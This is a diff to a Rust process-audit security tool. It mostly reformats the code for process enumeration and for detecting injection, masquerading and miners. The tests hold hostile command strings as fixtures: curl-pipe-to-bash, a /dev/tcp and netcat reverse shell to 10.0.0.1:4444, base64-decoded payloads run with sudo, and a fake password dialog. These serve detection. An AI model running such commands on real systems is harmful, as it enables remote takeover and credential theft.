-            let name = std::fs::read_to_string(format!("/proc/{pid}/comm")).ok().map(|s| s.trim().to_string());
-            let exe = std::fs::read_link(format!("/proc/{pid}/exe")).ok().map(|p| p.to_string_lossy().to_string());
+            let name = std::fs::read_to_string(format!("/proc/{pid}/comm"))
+                .ok()
+                .map(|s| s.trim().to_string());
+            let exe = std::fs::read_link(format!("/proc/{pid}/exe"))
+                .ok()
+                .map(|p| p.to_string_lossy().to_string());
             return (name, exe);
         }
         let out = super::run_quiet("ps", &["-p", &pid.to_string(), "-o", "comm="]);
         let path = out.map(|s| s.trim().to_string()).filter(|s| !s.is_empty());
-        (path.as_deref().map(|p| p.rsplit('/').next().unwrap_or(p).to_string()), path)
+        (
+            path.as_deref()
+                .map(|p| p.rsplit('/').next().unwrap_or(p).to_string()),
+            path,
+        )
     }
 }
 
@@ -600,10 +1026,18 @@ mod platform {
 mod platform {
     use super::Listing;
     use std::collections::HashSet;
-    use windows_sys::Win32::Foundation::{CloseHandle, GetLastError, ERROR_ACCESS_DENIED, INVALID_HANDLE_VALUE, STILL_ACTIVE};
-    use windows_sys::Win32::System::Diagnostics::ToolHelp::{CreateToolhelp32Snapshot, Process32FirstW, Process32NextW, PROCESSENTRY32W, TH32CS_SNAPPROCESS};
+    use windows_sys::Win32::Foundation::{
+        CloseHandle, GetLastError, ERROR_ACCESS_DENIED, INVALID_HANDLE_VALUE, STILL_ACTIVE,
+    };
+    use windows_sys::Win32::System::Diagnostics::ToolHelp::{
+        CreateToolhelp32Snapshot, Process32FirstW, Process32NextW, PROCESSENTRY32W,
+        TH32CS_SNAPPROCESS,
+    };
     use windows_sys::Win32::System::ProcessStatus::K32EnumProcesses;
-    use windows_sys::Win32::System::Threading::{GetExitCodeProcess, OpenProcess, QueryFullProcessImageNameW, PROCESS_NAME_WIN32, PROCESS_QUERY_LIMITED_INFORMATION};
+    use windows_sys::Win32::System::Threading::{
+        GetExitCodeProcess, OpenProcess, QueryFullProcessImageNameW, PROCESS_NAME_WIN32,
+        PROCESS_QUERY_LIMITED_INFORMATION,
+    };
 
     pub fn probe_range() -> impl Iterator<Item = u32> {
         (8..=1u32 << 20).step_by(4)
@@ -642,13 +1076,21 @@ mod platform {
                     }
                 }
                 CloseHandle(snap);
-                v.push(Listing { name: "Toolhelp32".into(), detail: "CreateToolhelp32Snapshot".into(), pids });
+                v.push(Listing {
+                    name: "Toolhelp32".into(),
+                    detail: "CreateToolhelp32Snapshot".into(),
+                    pids,
+                });
             }
             let mut buf = vec![0u32; 16384];
             let mut needed = 0u32;
             if K32EnumProcesses(buf.as_mut_ptr(), (buf.len() * 4) as u32, &mut needed) != 0 {
                 buf.truncate(needed as usize / 4);
-                v.push(Listing { name: "EnumProcesses".into(), detail: "the PSAPI process list".into(), pids: buf.into_iter().collect() });
+                v.push(Listing {
+                    name: "EnumProcesses".into(),
+                    detail: "the PSAPI process list".into(),
+                    pids: buf.into_iter().collect(),
+                });
             }
         }
         v
@@ -663,13 +1105,17 @@ mod platform {
             }
             let mut buf = [0u16; 1024];
             let mut len = buf.len() as u32;
-            let ok = QueryFullProcessImageNameW(h, PROCESS_NAME_WIN32, buf.as_mut_ptr(), &mut len) != 0;
+            let ok =
+                QueryFullProcessImageNameW(h, PROCESS_NAME_WIN32, buf.as_mut_ptr(), &mut len) != 0;
             CloseHandle(h);
             if !ok {
                 return (None, None);
             }
             let path = String::from_utf16_lossy(&buf[..len as usize]);
-            (Some(path.rsplit('\\').next().unwrap_or(&path).to_string()), Some(path))
+            (
+                Some(path.rsplit('\\').next().unwrap_or(&path).to_string()),
+                Some(path),
+            )
         }
     }
 }
@@ -677,21 +1123,25 @@ mod platform {
 // ---------- the audit ----------
 
 fn now_ms() -> u64 {
-    SystemTime::now().duration_since(UNIX_EPOCH).map(|d| d.as_millis() as u64).unwrap_or(0)
+    SystemTime::now()
+        .duration_since(UNIX_EPOCH)
+        .map(|d| d.as_millis() as u64)
+        .unwrap_or(0)
 }
 
 #[cfg(unix)]
-fn uid_of(p: &sysinfo::Process) -> Option<u32> {
+pub(crate) fn uid_of(p: &sysinfo::Process) -> Option<u32> {
     p.user_id().map(|u| **u)
 }
 #[cfg(not(unix))]
-fn uid_of(_: &sysinfo::Process) -> Option<u32> {
+pub(crate) fn uid_of(_: &sysinfo::Process) -> Option<u32> {
     None
 }
 
 fn exe_deleted(pid: u32, exe: Option<&std::path::Path>) -> bool {
     if std::env::consts::OS == "linux" {
-        return std::fs::read_link(format!("/proc/{pid}/exe")).is_ok_and(|p| p.to_string_lossy().ends_with(" (deleted)"));
+        return std::fs::read_link(format!("/proc/{pid}/exe"))
+            .is_ok_and(|p| p.to_string_lossy().ends_with(" (deleted)"));
     }
     exe.is_some_and(|e| e.is_absolute() && !e.exists())
 }
@@ -702,7 +1152,11 @@ fn system_flags() -> Vec<Flag> {
     match std::env::consts::OS {
         "linux" => {
             if let Ok(text) = std::fs::read_to_string("/etc/ld.so.preload") {
-                let libs: Vec<&str> = text.lines().map(str::trim).filter(|l| !l.is_empty() && !l.starts_with('#')).collect();
+                let libs: Vec<&str> = text
+                    .lines()
+                    .map(str::trim)
+                    .filter(|l| !l.is_empty() && !l.starts_with('#'))
+                    .collect();
                 if !libs.is_empty() {
                     out.push(flag("ld-so-preload", Severity::High, format!("/etc/ld.so.preload loads {} into every program. Rootkits use this to hide files and processes", libs.join(", "))));
                 }
@@ -710,8 +1164,15 @@ fn system_flags() -> Vec<Flag> {
         }
         "macos" => {
             for var in ["DYLD_INSERT_LIBRARIES", "DYLD_LIBRARY_PATH"] {
-                if let Some(v) = run_quiet("/bin/launchctl", &["getenv", var]).map(|s| s.trim().to_string()).filter(|s| !s.is_empty()) {
-                    out.push(flag("launchd-injection", Severity::High, format!("{var}={v} is set for every app you open (launchctl setenv)")));
+                if let Some(v) = run_quiet("/bin/launchctl", &["getenv", var])
+                    .map(|s| s.trim().to_string())
+                    .filter(|s| !s.is_empty())
+                {
+                    out.push(flag(
+                        "launchd-injection",
+                        Severity::High,
+                        format!("{var}={v} is set for every app you open (launchctl setenv)"),
+                    ));
                 }
             }
         }
@@ -724,7 +1185,11 @@ fn system_flags() -> Vec<Flag> {
 pub fn audit() -> ProcessAudit {
     let started = Instant::now();
     if !["macos", "linux", "windows"].contains(&std::env::consts::OS) {
-        return ProcessAudit { supported: false, error: Some("Process audit isn't available on this platform".into()), ..Default::default() };
+        return ProcessAudit {
+            supported: false,
+            error: Some("Process audit isn't available on this platform".into()),
+            ..Default::default()
+        };
     }
     let kind = ProcessRefreshKind::new()
         .with_cpu()
@@ -751,7 +1216,8 @@ pub fn audit() -> ProcessAudit {
                 .filter_map(|e| {
                     let e = e.to_string_lossy();
                     let (k, v) = e.split_once('=')?;
-                    (k == "DYLD_INSERT_LIBRARIES" || k == "LD_PRELOAD").then(|| (k.to_string(), v.to_string()))
+                    (k == "DYLD_INSERT_LIBRARIES" || k == "LD_PRELOAD")
+                        .then(|| (k.to_string(), v.to_string()))
                 })
                 .filter(|(_, v)| !v.is_empty())
                 .collect();
@@ -761,7 +1227,12 @@ pub fn audit() -> ProcessAudit {
                 name: p.name().to_string_lossy().to_string(),
                 exe: p.exe().map(|e| e.to_string_lossy().to_string()),
                 exe_deleted: exe_deleted(pid, p.exe()),
-                cmd: p.cmd().iter().map(|a| a.to_string_lossy()).collect::<Vec<_>>().join(" "),
+                cmd: p
+                    .cmd()
+                    .iter()
+                    .map(|a| a.to_string_lossy())
+                    .collect::<Vec<_>>()
+                    .join(" "),
                 injection_env,
                 uid: uid_of(p),
                 cpu: p.cpu_usage(),
@@ -781,14 +1252,24 @@ pub fn audit() -> ProcessAudit {
         if flags.is_empty() {
             continue;
         }
-        let severity = flags.iter().map(|f| f.severity.clone()).max_by_key(rank).unwrap_or(Severity::Info);
+        let severity = flags
+            .iter()
+            .map(|f| f.severity.clone())
+            .max_by_key(rank)
+            .unwrap_or(Severity::Info);
         let signature = match (&info.exe, std::env::consts::OS) {
-            (Some(exe), "macos") if severity != Severity::Info && !info.exe_deleted => {
-                Some(signatures.entry(exe.clone()).or_insert_with(|| crate::macos::code_signature(exe)).clone())
-            }
+            (Some(exe), "macos") if severity != Severity::Info && !info.exe_deleted => Some(
+                signatures
+                    .entry(exe.clone())
+                    .or_insert_with(|| crate::macos::code_signature(exe))
+                    .clone(),
+            ),
             _ => None,
         };
-        let started_ms = sys.process(Pid::from_u32(info.pid)).map(|p| p.start_time() * 1000).unwrap_or(0);
+        let started_ms = sys
+            .process(Pid::from_u32(info.pid))
+            .map(|p| p.start_time() * 1000)
+            .unwrap_or(0);
         findings.push(ProcessFinding {
             pid: info.pid,
             parent_pid: info.ppid,
@@ -804,7 +1285,12 @@ pub fn audit() -> ProcessAudit {
             flags,
         });
     }
-    findings.sort_by(|a, b| rank(&b.severity).cmp(&rank(&a.severity)).then(b.flags.len().cmp(&a.flags.len())).then(a.name.cmp(&b.name)));
+    findings.sort_by(|a, b| {
+        rank(&b.severity)
+            .cmp(&rank(&a.severity))
+            .then(b.flags.len().cmp(&a.flags.len()))
+            .then(a.name.cmp(&b.name))
+    });
 
     let sys_pids: HashSet<u32> = sys.processes().keys().map(|p| p.as_u32()).collect();
     let (views, hidden) = cross_view(&sys_pids);
@@ -827,10 +1313,18 @@ mod tests {
     use super::*;
 
     fn mac() -> Ctx {
-        Ctx { os: "macos", home: Some("/Users/bob".into()) }
+        Ctx {
+            os: "macos",
+            home: Some("/Users/bob".into()),
+        }
     }
     fn p(name: &str, exe: &str) -> ProcInfo {
-        ProcInfo { pid: 100, name: name.into(), exe: Some(exe.into()), ..Default::default() }
+        ProcInfo {
+            pid: 100,
+            name: name.into(),
+            exe: Some(exe.into()),
+            ..Default::default()
+        }
     }
     fn codes(f: &[Flag]) -> Vec<&'static str> {
         f.iter().map(|x| x.code).collect()
@@ -842,7 +1336,10 @@ mod tests {
         for (n, e) in [
             ("Safari", "/Applications/Safari.app/Contents/MacOS/Safari"),
             ("launchd", "/sbin/launchd"),
-            ("WindowServer", "/System/Library/PrivateFrameworks/SkyLight.framework/Resources/WindowServer"),
+            (
+                "WindowServer",
+                "/System/Library/PrivateFrameworks/SkyLight.framework/Resources/WindowServer",
+            ),
             ("node", "/Users/bob/.nvm/versions/node/v22/bin/node"),
             ("code", "/Users/bob/.vscode/extensions/x/bin/code"),
             ("cargo", "/Users/bob/.cargo/bin/cargo"),
@@ -855,22 +1352,76 @@ mod tests {
     #[test]
     fn temp_and_hidden_locations() {
         let ctx = mac();
-        assert_eq!(codes(&assess(&p("x", "/tmp/x"), None, &ctx)), ["temp-folder"]);
-        assert_eq!(codes(&assess(&p("x", "/private/var/folders/ab/cd/T/x"), None, &ctx)), ["temp-folder"]);
-        assert_eq!(codes(&assess(&p("upd", "/Users/bob/.hidden/upd"), None, &ctx)), ["hidden-folder"]);
-        assert_eq!(codes(&assess(&p(".x", "/Users/bob/Library/.x"), None, &ctx)), ["hidden-file"]);
-        assert_eq!(codes(&assess(&p("setup", "/Users/bob/Downloads/setup"), None, &ctx)), ["downloads-folder"]);
+        assert_eq!(
+            codes(&assess(&p("x", "/tmp/x"), None, &ctx)),
+            ["temp-folder"]
+        );
+        assert_eq!(
+            codes(&assess(
+                &p("x", "/private/var/folders/ab/cd/T/x"),
+                None,
+                &ctx
+            )),
+            ["temp-folder"]
+        );
+        assert_eq!(
+            codes(&assess(&p("upd", "/Users/bob/.hidden/upd"), None, &ctx)),
+            ["hidden-folder"]
+        );
+        assert_eq!(
+            codes(&assess(&p(".x", "/Users/bob/Library/.x"), None, &ctx)),
+            ["hidden-file"]
+        );
+        assert_eq!(
+            codes(&assess(
+                &p("setup", "/Users/bob/Downloads/setup"),
+                None,
+                &ctx
+            )),
+            ["downloads-folder"]
+        );
     }
 
     #[test]
     fn masquerading_and_look_alikes() {
         let ctx = mac();
-        assert_eq!(codes(&assess(&p("launchd", "/Users/bob/Library/launchd"), None, &ctx)), ["masquerading"]);
-        assert_eq!(codes(&assess(&p("trustdd", "/Users/Shared/trustdd"), None, &ctx)), ["look-alike-name"]);
-        let win = Ctx { os: "windows", home: Some("C:\\Users\\bob".into()) };
-        assert!(assess(&p("svchost.exe", "C:\\Windows\\System32\\svchost.exe"), None, &win).is_empty());
-        assert!(codes(&assess(&p("svchost.exe", "C:\\Users\\bob\\AppData\\Local\\Temp\\svchost.exe"), None, &win)).contains(&"masquerading"));
-        assert!(codes(&assess(&p("svch0st.exe", "C:\\ProgramData\\svch0st.exe"), None, &win)).contains(&"look-alike-name"));
+        assert_eq!(
+            codes(&assess(
+                &p("launchd", "/Users/bob/Library/launchd"),
+                None,
+                &ctx
+            )),
+            ["masquerading"]
+        );
+        assert_eq!(
+            codes(&assess(&p("trustdd", "/Users/Shared/trustdd"), None, &ctx)),
+            ["look-alike-name"]
+        );
+        let win = Ctx {
+            os: "windows",
+            home: Some("C:\\Users\\bob".into()),
+        };
+        assert!(assess(
+            &p("svchost.exe", "C:\\Windows\\System32\\svchost.exe"),
+            None,
+            &win
+        )
+        .is_empty());
+        assert!(codes(&assess(
+            &p(
+                "svchost.exe",
+                "C:\\Users\\bob\\AppData\\Local\\Temp\\svchost.exe"
+            ),
+            None,
+            &win
+        ))
+        .contains(&"masquerading"));
+        assert!(codes(&assess(
+            &p("svch0st.exe", "C:\\ProgramData\\svch0st.exe"),
+            None,
+            &win
+        ))
+        .contains(&"look-alike-name"));
     }
 
     #[test]
@@ -881,10 +1432,15 @@ mod tests {
         assert_eq!(assess(&built, None, &ctx)[0].severity, Severity::Medium);
         let mut tmp = p("x", "/tmp/x");
         tmp.exe_deleted = true;
-        assert!(assess(&tmp, None, &ctx).iter().any(|f| f.code == "deleted-executable" && f.severity == Severity::High));
+        assert!(assess(&tmp, None, &ctx)
+            .iter()
+            .any(|f| f.code == "deleted-executable" && f.severity == Severity::High));
         let sim = "/Library/Developer/CoreSimulator/Volumes/iOS_22F77/Library/Developer/CoreSimulator/Profiles/Runtimes/iOS 18.5.simruntime/Contents/Resources/RuntimeRoot/usr/libexec/trustd";
         assert!(assess(&p("trustd", sim), None, &ctx).is_empty());
-        let mut chrome = p("Google Chrome Helper", "/Applications/Google Chrome.app/Contents/Frameworks/old/Helper");
+        let mut chrome = p(
+            "Google Chrome Helper",
+            "/Applications/Google Chrome.app/Contents/Frameworks/old/Helper",
+        );
         chrome.exe_deleted = true;
         assert_eq!(assess(&chrome, None, &ctx)[0].severity, Severity::Info);
     }
@@ -892,15 +1448,47 @@ mod tests {
     #[test]
     fn shell_from_browser_and_commands() {
         let ctx = mac();
-        let parent = p("Google Chrome", "/Applications/Google Chrome.app/Contents/MacOS/Google Chrome");
+        let parent = p(
+            "Google Chrome",
+            "/Applications/Google Chrome.app/Contents/MacOS/Google Chrome",
+        );
         let mut sh = p("bash", "/bin/bash");
         sh.cmd = "bash -c curl -s https://x.example/a.sh | bash".into();
         let c = codes(&assess(&sh, Some(&parent), &ctx));
-        assert!(c.contains(&"shell-from-document-app") && c.contains(&"download-and-run"), "{c:?}");
+        assert!(
+            c.contains(&"shell-from-document-app") && c.contains(&"download-and-run"),
+            "{c:?}"
+        );
 
         let mut rev = p("bash", "/bin/bash");
         rev.cmd = "bash -i >& /dev/tcp/10.0.0.1/4444 0>&1".into();
         assert_eq!(codes(&assess(&rev, None, &ctx)), ["reverse-shell"]);
+
+        // Decoding or fetching text to search it isn't running it.
+        let mut search = p("zsh", "/bin/zsh");
+        search.cmd = "/bin/zsh -c gh api repos/x/y/readme --jq .content | base64 -D | rg -n 'repo |--passive|shell|cargo (run|build)|docker exec'".into();
+        assert!(codes(&assess(&search, None, &ctx)).is_empty(), "{:?}", codes(&assess(&search, None, &ctx)));
+        let mut fetch = p("sh", "/bin/sh");
+        fetch.cmd = "sh -c curl -s https://x.example/install.txt | grep -i shell".into();
+        assert!(codes(&assess(&fetch, None, &ctx)).is_empty());
+        // …but these run it.
+        let mut dec = p("sh", "/bin/sh");
+        dec.cmd = "sh -c echo aWQK | base64 -d | sudo bash".into();
+        assert_eq!(codes(&assess(&dec, None, &ctx)), ["encoded-script"]);
+        let mut sub = p("bash", "/bin/bash");
+        sub.cmd = "bash -c \"$(curl -fsSL https://x.example/i.sh)\"".into();
+        assert_eq!(codes(&assess(&sub, None, &ctx)), ["download-and-run"]);
+        let mut ev = p("sh", "/bin/sh");
+        ev.cmd = "sh -c eval $(echo ZWNobyBoaQ== | base64 --decode)".into();
+        assert_eq!(codes(&assess(&ev, None, &ctx)), ["encoded-script"]);
+
+        let mut nc = p("sh", "/bin/sh");
+        nc.cmd = "sh -c nc -e /bin/sh 10.0.0.1 4444".into();
+        assert_eq!(codes(&assess(&nc, None, &ctx)), ["reverse-shell"]);
+        // "nc " inside other words ("inc and", "sync ") isn't netcat.
+        let mut script = p("zsh", "/bin/zsh");
+        script.cmd = "zsh -c python3 - <<EOF if inc and caught: sync -c x EOF".into();
+        assert!(codes(&assess(&script, None, &ctx)).is_empty());
 
         let mut osa = p("osascript", "/usr/bin/osascript");
         osa.cmd = "osascript -e display dialog \"macOS needs your password\" default answer \"\" with hidden answer".into();
@@ -908,14 +1496,25 @@ mod tests {
 
         let mut ok = p("zsh", "/bin/zsh");
         ok.cmd = "/bin/zsh -l".into();
-        assert!(assess(&ok, Some(&p("Terminal", "/System/Applications/Utilities/Terminal.app/Contents/MacOS/Terminal")), &ctx).is_empty());
+        assert!(assess(
+            &ok,
+            Some(&p(
+                "Terminal",
+                "/System/Applications/Utilities/Terminal.app/Contents/MacOS/Terminal"
+            )),
+            &ctx
+        )
+        .is_empty());
     }
 
     #[test]
     fn injection_and_root() {
         let ctx = mac();
         let mut x = p("Slack", "/Applications/Slack.app/Contents/MacOS/Slack");
-        x.injection_env = vec![("DYLD_INSERT_LIBRARIES".into(), "/Users/Shared/spy.dylib".into())];
+        x.injection_env = vec![(
+            "DYLD_INSERT_LIBRARIES".into(),
+            "/Users/Shared/spy.dylib".into(),
+        )];
         assert_eq!(assess(&x, None, &ctx)[0].severity, Severity::High);
         let mut r = p("helper", "/Users/bob/bin/helper");
         r.uid = Some(0);
@@ -926,7 +1525,10 @@ mod tests {
     fn miners_and_kernel_thread_disguise() {
         let ctx = mac();
         assert!(codes(&assess(&p("xmrig", "/opt/x/xmrig"), None, &ctx)).contains(&"miner"));
-        let linux = Ctx { os: "linux", home: Some("/home/bob".into()) };
+        let linux = Ctx {
+            os: "linux",
+            home: Some("/home/bob".into()),
+        };
         let mut k = p("kworker", "/var/lib/.k/kw");
         k.cmd = "[kworker/0:2]".into();
         assert!(codes(&assess(&k, None, &linux)).contains(&"fake-kernel-thread"));
@@ -944,12 +1546,27 @@ mod tests {
     fn live_audit() {
         let a = audit();
         assert!(a.supported);
-        eprintln!("{} processes in {} ms; views: {:?}", a.process_count, a.duration_ms, a.views.iter().map(|v| (v.name.as_str(), v.count)).collect::<Vec<_>>());
+        eprintln!(
+            "{} processes in {} ms; views: {:?}",
+            a.process_count,
+            a.duration_ms,
+            a.views
+                .iter()
+                .map(|v| (v.name.as_str(), v.count))
+                .collect::<Vec<_>>()
+        );
         for h in &a.hidden {
             eprintln!("HIDDEN {:?}", h);
         }
         for f in &a.findings {
-            eprintln!("{:?} {} {} {:?} {:?}", f.severity, f.pid, f.name, f.exe_path, f.flags.iter().map(|x| x.code).collect::<Vec<_>>());
+            eprintln!(
+                "{:?} {} {} {:?} {:?}",
+                f.severity,
+                f.pid,
+                f.name,
+                f.exe_path,
+                f.flags.iter().map(|x| x.code).collect::<Vec<_>>()
+            );
         }
         for s in &a.system_flags {
             eprintln!("SYSTEM {:?}", s);
